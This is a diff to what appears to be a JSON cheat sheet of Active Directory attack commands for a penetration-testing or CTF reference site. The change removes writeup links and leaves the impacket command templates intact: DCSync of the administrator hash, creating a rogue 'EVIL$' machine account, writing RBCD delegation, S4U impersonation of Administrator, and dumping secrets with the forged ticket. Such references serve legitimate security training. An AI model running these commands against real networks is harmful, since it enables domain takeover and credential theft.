@@ -993,11 +993,7 @@
      "lbl": "DCSync a single user (secretsdump)",
      "cmd": "impacket-secretsdump {{DOMAIN}}/{{USER}}:'{{PASS}}'@{{IP}} -just-dc-user {{DOMAIN}}/administrator",
      "tool": "impacket",
-     "when": "you have replication rights (DS-Replication-Get-Changes*)",
-     "ref": {
-      "url": "/writeups/htb-machines/support/",
-      "name": "Support"
-     }
+     "when": "you have replication rights (DS-Replication-Get-Changes*)"
     },
     {
      "lbl": "Dump the whole domain (NTDS)",
@@ -1043,39 +1039,23 @@
      "lbl": "Add a computer account (MAQ default 10)",
      "cmd": "impacket-addcomputer {{DOMAIN}}/{{USER}}:'{{PASS}}' -computer-name 'EVIL$' -computer-pass 'Passw0rd!' -dc-ip {{IP}}",
      "tool": "impacket",
-     "when": "MachineAccountQuota > 0",
-     "ref": {
-      "url": "/writeups/htb-machines/support/",
-      "name": "Support"
-     }
+     "when": "MachineAccountQuota > 0"
     },
     {
      "lbl": "Write RBCD onto the target computer",
      "cmd": "impacket-rbcd -delegate-from 'EVIL$' -delegate-to 'TARGET$' -action write {{DOMAIN}}/{{USER}}:'{{PASS}}' -dc-ip {{IP}}",
      "tool": "impacket",
-     "when": "GenericWrite/GenericAll over the target computer",
-     "ref": {
-      "url": "/writeups/htb-machines/support/",
-      "name": "Support"
-     }
+     "when": "GenericWrite/GenericAll over the target computer"
     },
     {
      "lbl": "S4U: impersonate Administrator to the host",
      "cmd": "impacket-getST -spn cifs/{{DC}}.{{DOMAIN}} -impersonate administrator {{DOMAIN}}/'EVIL$':'Passw0rd!' -dc-ip {{IP}}",
-     "tool": "impacket",
-     "ref": {
-      "url": "/writeups/htb-machines/support/",
-      "name": "Support"
-     }
+     "tool": "impacket"
     },
     {
      "lbl": "Use the ticket",
      "cmd": "export KRB5CCNAME=administrator.ccache; impacket-secretsdump -k -no-pass {{DOMAIN}}/administrator@{{DC}}.{{DOMAIN}}",
-     "tool": "impacket",
-     "ref": {
-      "url": "/writeups/htb-machines/support/",
-      "name": "Support"
-     }
+     "tool": "impacket"
     },
     {
      "lbl": "Find constrained-delegation accounts",
